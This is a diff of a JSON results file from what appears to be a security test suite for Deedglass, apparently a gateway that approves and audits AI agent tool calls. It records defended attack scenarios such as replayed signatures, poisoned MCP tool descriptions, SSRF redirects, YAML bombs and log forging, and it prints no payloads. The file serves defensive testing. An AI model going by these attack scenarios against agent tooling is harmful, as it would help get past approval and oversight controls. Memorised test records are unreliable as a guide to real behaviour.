       "detail": "REJECTED (a bare 401 for the bad and the stale signature; the replay answers 200 and changes nothing); the approval is decided once",
       "status": "matched",
       "line": "401 · stale 401 · replay no-op · decided once",
-      "ms": 630,
+      "ms": 631,
       "evidence": {
         "after": {
           "status": "approved",
@@ -1462,7 +1464,7 @@
       "detail": "REJECTED (self_approval; the approval stays pending and nothing runs)",
       "status": "matched",
       "line": "self_approval · in Slack · 0 votes",
-      "ms": 200,
+      "ms": 197,
       "evidence": {
         "after": {
           "action_status": "pending_approval",
@@ -1483,7 +1485,7 @@
       "detail": "REJECTED (already_countersigned for the second vote every time); 1 of 2 remains and nothing runs",
       "status": "matched",
       "line": "already_countersigned · 10 of 10 rounds · 1 of 2",
-      "ms": 312,
+      "ms": 320,
       "evidence": {
         "clean_rounds": 10,
         "rounds": [
@@ -1530,40 +1532,6 @@
               "required": 2
             },
             "codes": [
-              "already_countersigned",
-              ""
-            ],
-            "statuses": [
-              409,
-              200
-            ]
-          },
-          {
-            "after": {
-              "action_status": "pending_approval",
-              "approval_status": "pending",
-              "countersigned": 1,
-              "executions": 0,
-              "required": 2
-            },
-            "codes": [
-              "already_countersigned",
-              ""
-            ],
-            "statuses": [
-              409,
-              200
-            ]
-          },
-          {
-            "after": {
-              "action_status": "pending_approval",
-              "approval_status": "pending",
-              "countersigned": 1,
-              "executions": 0,
-              "required": 2
-            },
-            "codes": [
               "",
               "already_countersigned"
             ],
@@ -1655,6 +1623,40 @@
             "statuses": [
               409,
               200
+            ]
+          },
+          {
+            "after": {
+              "action_status": "pending_approval",
+              "approval_status": "pending",
+              "countersigned": 1,
+              "executions": 0,
+              "required": 2
+            },
+            "codes": [
+              "already_countersigned",
+              ""
+            ],
+            "statuses": [
+              409,
+              200
+            ]
+          },
+          {
+            "after": {
+              "action_status": "pending_approval",
+              "approval_status": "pending",
+              "countersigned": 1,
+              "executions": 0,
+              "required": 2
+            },
+            "codes": [
+              "",
+              "already_countersigned"
+            ],
+            "statuses": [
+              200,
+              409
             ]
           }
         ]
@@ -1668,7 +1670,7 @@
       "detail": "REJECTED (approver_not_eligible for approve; insufficient_role for the other three); nothing changes",
       "status": "matched",
       "line": "approver_not_eligible · insufficient_role ×3",
-      "ms": 222,
+      "ms": 268,
       "evidence": {
         "activate": {
           "error.code": "insufficient_role",
@@ -1711,7 +1713,7 @@
       "detail": "REJECTED (csrf_failed); no state change",
       "status": "matched",
       "line": "csrf_failed · no header · another session's token",
-      "ms": 60,
+      "ms": 70,
       "evidence": {
         "agents": [
           11,
@@ -1740,7 +1742,7 @@
       "detail": "REJECTED (no org A event delivered; 0 ids leaked)",
       "status": "matched",
       "line": "0 events from acme · person and admin key",
-      "ms": 5076,
+      "ms": 5074,
       "evidence": {
         "acme_events": 16,
         "acme_ids_seen": 0,
@@ -1752,7 +1754,7 @@
           200,
           200
         ],
-        "last_event_id": "1f6hh0.17"
+        "last_event_id": "eh1g2q.17"
       }
     },
     {
@@ -1763,7 +1765,7 @@
       "detail": "REJECTED (org_stopped) for every call that starts after stop + 2 s; none executes after",
       "status": "matched",
       "line": "org_stopped · 10 of 10 rounds · 0 executed after stop + 2 s",
-      "ms": 39484,
+      "ms": 39566,
       "evidence": {
         "clean_rounds": 10,
         "rounds": [
@@ -1832,16 +1834,16 @@
             "stop": 200
           },
           {
-            "after_cut": 69,
-            "calls": 242,
+            "after_cut": 70,
+            "calls": 243,
             "executed_after_cut": "0",
-            "org_stopped": 69,
+            "org_stopped": 70,
             "start": 200,
             "stop": 200
           },
           {
             "after_cut": 69,
-            "calls": 242,
+            "calls": 243,
             "executed_after_cut": "0",
             "org_stopped": 69,
             "start": 200,
@@ -1858,7 +1860,7 @@
       "detail": "DETECTED (connector.tool_hidden, description_flagged, sealed for each tool); the tools are hidden from tools/list and a call is tool_unknown",
       "status": "matched",
       "line": "hidden from clients · tool_unknown · 3 deeds",
-      "ms": 144,
+      "ms": 183,
       "evidence": {
         "admin_line_logged": true,
         "clean_tool": {
@@ -1886,7 +1888,7 @@
       "detail": "DENIED (tool_unknown: the changed tool is hidden and refused until Deedglass restarts; nothing reaches the upstream); connector.tool_hidden (definition_changed) is sealed",
       "status": "matched",
       "line": "definition changed · hidden · tool_unknown · 1 deed",
-      "ms": 525,
+      "ms": 516,
       "evidence": {
         "after": [
           "read_file"
@@ -1909,7 +1911,7 @@
       "detail": "REJECTED (validation_failed for the unqualified name read_file); each qualified name reaches only its own upstream",
       "status": "matched",
       "line": "validation_failed · qualified names only",
-      "ms": 95,
+      "ms": 106,
       "evidence": {
         "bare": {
           "action": "",
@@ -1938,8 +1940,8 @@
       "actual": "BLOCKED",
       "detail": "BLOCKED (too_large for the 50 MiB result, read no further than 4 MiB; upstream_error for the 10,000-deep result); reported as unknown, never as executed; the action is sealed; server memory grows < 64 MiB",
       "status": "matched",
-      "line": "too_large · upstream_error · unknown · +4 MiB",
-      "ms": 392,
+      "line": "too_large · upstream_error · unknown · +1 MiB",
+      "ms": 367,
       "evidence": {
         "big": {
           "code": "too_large",
@@ -1951,8 +1953,8 @@
           "execution": "unknown",
           "state": "sealed"
         },
-        "ms": 278,
-        "server_rss_growth_mib": "3.6"
+        "ms": 266,
+        "server_rss_growth_mib": "1.4"
       }
     },
     {
@@ -1963,7 +1965,7 @@
       "detail": "BLOCKED (connector_unavailable for a server that is down; timeout for one that hangs); nothing reported as executed",
       "status": "matched",
       "line": "connector_unavailable · timeout · unknown",
-      "ms": 6090,
+      "ms": 6106,
       "evidence": {
         "down": {
           "action": "",
@@ -1974,7 +1976,7 @@
         "hang": {
           "code": "timeout",
           "execution": "unknown",
-          "ms": 1524
+          "ms": 1521
         }
       }
     },
@@ -1986,7 +1988,7 @@
       "detail": "BLOCKED (answered with a JSON-RPC error and never relayed to the client unless --allow-server-requests names the method; logged)",
       "status": "matched",
       "line": "sampling and elicitation refused · roots/list passed · logged",
-      "ms": 4076,
+      "ms": 4099,
       "evidence": {
         "client_saw": [
           "roots/list"
@@ -2007,7 +2009,7 @@
       "detail": "REJECTED (stripe_live_key_refused for the credential; validation_failed for a key in PATCH's config or description); the vault is unchanged",
       "status": "matched",
       "line": "stripe_live_key_refused · validation_failed ×2 · vault unchanged",
-      "ms": 74,
+      "ms": 232,
       "evidence": {
         "credential": {
           "error.code": "stripe_live_key_refused",
@@ -2033,7 +2035,7 @@
       "detail": "BLOCKED (destination blocked at delivery, 0 dials; a redirect is never followed, 0 hits on its target)",
       "status": "matched",
       "line": "destination blocked at delivery · redirect not followed · 0 hits",
-      "ms": 83,
+      "ms": 136,
       "evidence": {
         "rebind": {
           "create": 201,
@@ -2058,20 +2060,20 @@
       "actual": "REJECTED",
       "detail": "REJECTED (policy_invalid: yaml_alias and yaml_too_complex; request_too_large for 10^6 nodes and the 20 MiB file) in < 200 ms; server memory grows < 64 MiB",
       "status": "matched",
-      "line": "yaml_alias · yaml_too_complex · 413 ×2 · ≤ 21 ms · +1 MiB",
-      "ms": 155,
+      "line": "yaml_alias · yaml_too_complex · 413 ×2 · ≤ 26 ms · +0 MiB",
+      "ms": 204,
       "evidence": {
         "1e6_nodes": {
           "diagnostics": null,
           "error.code": "request_too_large",
-          "ms": 2,
+          "ms": 3,
           "rss_mib": "0.0",
           "status": 413
         },
         "20_mib": {
           "diagnostics": null,
           "error.code": "request_too_large",
-          "ms": 21,
+          "ms": 26,
           "rss_mib": "0.0",
           "status": 413
         },
@@ -2080,8 +2082,8 @@
             "yaml_too_complex"
           ],
           "error.code": "policy_invalid",
-          "ms": 21,
-          "rss_mib": "0.5",
+          "ms": 26,
+          "rss_mib": "0.0",
           "status": 400
         },
         "aliases": {
@@ -2089,8 +2091,8 @@
             "yaml_alias"
           ],
           "error.code": "policy_invalid",
-          "ms": 3,
-          "rss_mib": "0.2",
+          "ms": 5,
+          "rss_mib": "0.3",
           "status": 400
         }
       }
@@ -2102,8 +2104,8 @@
       "actual": "REJECTED",
       "detail": "REJECTED (policy_invalid: cel_nesting and cel_cost at lint); at run time the rule stops at its limit and the action is denied, never allowed",
       "status": "matched",
-      "line": "cel_nesting · cel_cost at lint · 20,000 items: policy_unavailable in 102 ms",
-      "ms": 305,
+      "line": "cel_nesting · cel_cost at lint · 20,000 items: policy_denied in 266 ms",
+      "ms": 951,
       "evidence": {
         "lint_cost": {
           "diagnostics": [
@@ -2121,11 +2123,11 @@
         },
         "runtime_huge": {
           "decision": "deny",
-          "error.code": "policy_unavailable",
-          "message": "Deedglass could not evaluate the policy for this action, so it did not run. An admin can check Console › Policies.",
-          "ms": 102,
-          "rss_mib": "8.9",
-          "rule": "unavailable",
+          "error.code": "policy_denied",
+          "message": "Blocked by policy \"items-positive\": Deedglass stopped evaluating this rule at its cost limit of 100,000, so the action did not run. Send smaller arguments, or ask an admin to simplify the rule in Console › Policies.",
+          "ms": 266,
+          "rss_mib": "5.5",
+          "rule": "items-positive",
           "status": 403
         },
         "runtime_small": {
@@ -2143,11 +2145,11 @@
       "detail": "DETECTED (the database refuses the second child through UNIQUE (org_id, prev_hash); deedglass verify reports chain_prev_hash_mismatch or chain_seq_out_of_order at seq N)",
       "status": "matched",
       "line": "fork refused (23505) · chain_prev_hash_mismatch",
-      "ms": 266,
+      "ms": 779,
       "evidence": {
         "export": {
-          "anchor": "2965:sha256:0fda04e5a326e3c171bb6874a4ee61550cfa01759d135c8371955b93c24ff32f",
-          "deeds": 2968,
+          "anchor": "2967:sha256:3d3d719cbdf93c57db30b111eb630110dd260a066ceec0275a89963e0b17665d",
+          "deeds": 2970,
           "status": 200
         },
         "fork_insert": {
@@ -2161,12 +2163,12 @@
         },
         "verify_intact": {
           "exit": 0,
-          "out": "{\n  \"object\": \"verification_report\",\n  \"result\": \"valid\",\n  \"deeds\": 2968,\n  \"intact\": 2968,\n  \"org\": \"org_01m60rpjn89hfmyth3njpa2kvz\",\n  \"first_seq\": 1,\n  \"last_seq\": 2968,\n  \"from\": \"2026-10-28T08:05:51.915Z\",\n  \"to\": \"2026-10-28T08:08:51.388Z\",\n  \"chain\": {\n    \"status\": \"intact\",\n    \"anchor\": {…"
+          "out": "{\n  \"object\": \"verification_report\",\n  \"result\": \"valid\",\n  \"deeds\": 2970,\n  \"intact\": 2970,\n  \"org\": \"org_01mascyszxatcsn11zydkpa0wt\",\n  \"first_seq\": 1,\n  \"last_seq\": 2970,\n  \"from\": \"2026-12-26T14:44:26.752Z\",\n  \"to\": \"2026-12-26T14:47:29.626Z\",\n  \"chain\": {\n    \"status\": \"intact\",\n    \"anchor\": {…"
         },
         "verify_spliced": {
           "code": "chain_prev_hash_mismatch",
           "exit": 1,
-          "out": "{\n  \"object\": \"verification_report\",\n  \"result\": \"invalid\",\n  \"deeds\": 1,\n  \"intact\": 0,\n  \"org\": null,\n  \"first_seq\": null,\n  \"last_seq\": null,\n  \"from\": null,\n  \"to\": null,\n  \"chain\": {\n    \"status\": \"broken\",\n    \"anchor\": {\n      \"kind\": \"deed\",\n      \"seq\": 2965,\n      \"body_hash\": \"sha256:0fda04e5a326e3c171bb6874a4ee61550cfa01759d135c8371955b93c24ff32f\"\n    }\n  },\n  \"seal_keys\": [],\n  \"keys_…"
+          "out": "{\n  \"object\": \"verification_report\",\n  \"result\": \"invalid\",\n  \"deeds\": 1,\n  \"intact\": 0,\n  \"org\": null,\n  \"first_seq\": null,\n  \"last_seq\": null,\n  \"from\": null,\n  \"to\": null,\n  \"chain\": {\n    \"status\": \"broken\",\n    \"anchor\": {\n      \"kind\": \"deed\",\n      \"seq\": 2967,\n      \"body_hash\": \"sha256:3d3d719cbdf93c57db30b111eb630110dd260a066ceec0275a89963e0b17665d\"\n    }\n  },\n  \"seal_keys\": [],\n  \"keys_…"
         }
       }
     },
@@ -2178,7 +2180,7 @@
       "detail": "REJECTED (intent_invalid: clock window)",
       "status": "matched",
       "line": "intent_invalid · +10 min · -10 min · now runs",
-      "ms": 102,
+      "ms": 146,
       "evidence": {
         "future": {
           "error.code": "intent_invalid",
@@ -2202,7 +2204,7 @@
       "detail": "DETECTED (replies that break the phrasing rules are thrown away and the template stands; a reply that passes is marked as AI wording); the payload carries placeholders, never the org's names; the policy diff is never sent or changed",
       "status": "matched",
       "line": "5 of 5 replies thrown away · 1 marked as AI wording · 0 names sent",
-      "ms": 65,
+      "ms": 121,
       "evidence": {
         "diff_unchanged": true,
         "names_or_diff_sent": 0,
@@ -2226,19 +2228,19 @@
       "actual": "REJECTED",
       "detail": "REJECTED (request_too_large for 1 MiB + 1; validation_failed for args 129 deep and the 10,000-deep body) in < 200 ms; server memory grows < 64 MiB",
       "status": "matched",
-      "line": "413 · validation_failed ×2 · ≤ 1 ms · +0 MiB",
-      "ms": 88,
+      "line": "413 · validation_failed ×2 · ≤ 2 ms · +0 MiB",
+      "ms": 157,
       "evidence": {
         "1mib_plus_1": {
           "error.code": "request_too_large",
-          "ms": 1,
+          "ms": 2,
           "param": "",
-          "rss_mib": "0.0",
+          "rss_mib": "0.1",
           "status": 413
         },
         "args_depth_129": {
           "error.code": "validation_failed",
-          "ms": 0,
+          "ms": 1,
           "param": "args",
           "rss_mib": "0.0",
           "status": 400
@@ -2260,7 +2262,7 @@
       "detail": "REDACTED (control characters escaped in every sink; 0 raw ESC bytes)",
       "status": "matched",
       "line": "0 raw control bytes in 7 sinks · 0 forged log lines",
-      "ms": 2210,
+      "ms": 2316,
       "evidence": {
         "action": "succeeded",
         "bad_tool": {
@@ -2271,7 +2273,7 @@
           "error.code": "tool_unknown",
           "status": 404
         },
-        "cli_show_head": "fake.echo  attacker · 2026-10-28 08:08:53 UTC\n  decision   allow · rule allow-reads · pv_01m60rpj…\n  execution  executed · 0 ms\n  check      Claimed · Matches · reported\n             ✓ Claimed  The tool reported success.\n  record     seq 2,979 · deed_01m60rw4… · sealed with sk_01m60rpj…",
+        "cli_show_head": "fake.echo  attacker · 2026-12-26 14:47:33 UTC\n  decision   allow · rule allow-reads · pv_01mascyt…\n  execution  executed · 0 ms\n  check      Claimed · Matches · reported\n             ✓ Claimed  The tool reported success.\n  record     seq 2,981 · deed_01masd4f… · sealed with sk_01mascys…",
         "forged_log_lines": 0,
         "raw_control_bytes": {
           "api_action": 0,
@@ -2292,7 +2294,7 @@
       "detail": "MISMATCH at L1 (fhir_conditional_matched: the server returned an existing resource version and this action created none; never VERIFIED)",
       "status": "matched",
       "line": "fhir_conditional_matched · HTTP 200 · 0 versions written",
-      "ms": 106,
+      "ms": 125,
       "evidence": {
         "codes": [
           "fhir_conditional_matched"
@@ -2314,7 +2316,7 @@
       "detail": "VERIFIED at L1 (the fields match) with the note fhir_no_new_version naming the unchanged version; the record never shows a new version",
       "status": "matched",
       "line": "fhir_no_new_version · version 1 kept",
-      "ms": 87,
+      "ms": 93,
       "evidence": {
         "codes": [
           "readback_matched",
@@ -2337,7 +2339,7 @@
       "detail": "MISMATCH at L1 (fhir_field_changed with the field's path; server-added meta and generated narrative don't count)",
       "status": "matched",
       "line": "fhir_field_changed · status · tag and narrative ignored",
-      "ms": 84,
+      "ms": 105,
       "evidence": {
         "codes": [
           "fhir_field_changed"
@@ -2356,7 +2358,7 @@
       "detail": "UNVERIFIABLE (the action is unknown; fhir_history_no_match names the gap); never VERIFIED and never MISMATCH",
       "status": "matched",
       "line": "unknown · fhir_history_no_match · the server committed 1 version",
-      "ms": 84,
+      "ms": 114,
       "evidence": {
         "codes": [
           "fhir_history_no_match"
@@ -2377,7 +2379,7 @@
       "detail": "DETECTED (the other writer's version is reported as out_of_band and isn't bound to the action; the action's verdict comes from its own transaction only)",
       "status": "matched",
       "line": "out_of_band · 1 unattributed transaction · the action's own VERIFIED at L2",
-      "ms": 449,
+      "ms": 468,
       "evidence": {
         "codes": [
           "version_matched",
@@ -2391,7 +2393,7 @@
           ],
           [
             "bound",
-            "act_01m60rw9h6pvvedeatd78eszcr",
+            "act_01masd4nbczj6egdrnv62tc9sn",
             "old_image_missing:public.hfj_res_ver,old_image_missing:public.hfj_resource"
           ]
         ],
@@ -2409,7 +2411,7 @@
       "detail": "DETECTED (the version is reported as request_id_reused and is never bound: binding needs the version the server reported to this action, so the forged version never makes the action VERIFIED)",
       "status": "matched",
       "line": "request_id_reused · decoder.alert · never bound; the action's own transaction judged",
-      "ms": 104,
+      "ms": 121,
       "evidence": {
         "alert": true,
         "codes": [
@@ -2419,12 +2421,12 @@
         "frames": [
           [
             "request_id_reused",
-            "act_01m60rwa53gy8jx9451aav8j19",
+            "act_01masd4p1f6xxeddhbpbmrr2a9",
             "old_image_missing:public.hfj_res_ver"
           ],
           [
             "bound",
-            "act_01m60rwa53gy8jx9451aav8j19",
+            "act_01masd4p1f6xxeddhbpbmrr2a9",
             "old_image_missing:public.hfj_res_ver"
           ]
         ],
@@ -2439,15 +2441,15 @@
       "actual": "MISMATCH",
       "detail": "MISMATCH at L2 (fhir_extra_versions: the action's transaction committed 2 resource versions, the call reported 1; the extra resource is named)",
       "status": "matched",
-      "line": "fhir_extra_versions · Patient/ghost-464739000 committed in the same transaction",
-      "ms": 109,
+      "line": "fhir_extra_versions · Patient/ghost-916024000 committed in the same transaction",
+      "ms": 105,
       "evidence": {
         "codes": [
           "fhir_extra_versions",
           "version_matched"
         ],
         "level": "L2",
-        "message": "This action's transaction committed 2 resource versions, and the call reported 1. Also written: Patient/ghost-464739000 version 1.",
+        "message": "This action's transaction committed 2 resource versions, and the call reported 1. Also written: Patient/ghost-916024000 version 1.",
         "verdict": "MISMATCH"
       }
     },
@@ -2459,7 +2461,7 @@
       "detail": "UNVERIFIABLE (L2 gap large_object_not_replicated); never MISMATCH and never VERIFIED",
       "status": "matched",
       "line": "large_object_not_replicated · L1 matched, L2 can't compare",
-      "ms": 95,
+      "ms": 98,
       "evidence": {
         "l1": [
           "level_below_required",
@@ -2480,7 +2482,7 @@
       "detail": "NO EFFECT (fhir_version_conflict: the action is sealed as failed, isn't retried, and no version is created or claimed)",
       "status": "matched",
       "line": "fhir_version_conflict · HTTP 409 · sent once",
-      "ms": 108,
+      "ms": 98,
       "evidence": {
         "failed": "",
         "sent": 1,
@@ -2499,12 +2501,12 @@
       "detail": "DENIED (no request leaves; a deed with decision deny is sealed; the server's history is unchanged)",
       "status": "matched",
       "line": "default deny · 0 requests to the server",
-      "ms": 78,
+      "ms": 71,
       "evidence": {
         "denied": "",
         "hits": [
-          23,
-          23
+          28,
+          28
         ],
         "status": 403
       }
@@ -2517,7 +2519,7 @@
       "detail": "REDACTED (once the action is sealed the planted values appear in no action row, deed, event, export or log line of the org; only ids and digests remain)",
       "status": "matched",
       "line": "3 planted values · 0 hits in 39 tables, the export and the log",
-      "ms": 1932,
+      "ms": 1437,
       "evidence": {
         "digests_shown": true,
         "export": {
@@ -2542,12 +2544,12 @@
       "detail": "DENIED (the pack's no-delete-clinical rule; no request leaves; the deed names the rule)",
       "status": "matched",
       "line": "no-delete-clinical · 0 requests to the server · the Observation is still there",
-      "ms": 172,
+      "ms": 185,
       "evidence": {
         "denied": "",
         "hits": [
-          28,
-          28
+          34,
+          34
         ],
         "status": 403,
         "still_there": true
@@ -2562,8 +2564,8 @@
   "invariants": {
     "chains": "intact",
     "secrets_seen": 0,
-    "log_lines": 8221,
-    "rows_scanned": 21929,
-    "bodies_seen": 10155
+    "log_lines": 8231,
+    "rows_scanned": 21943,
+    "bodies_seen": 10187
   }
 }
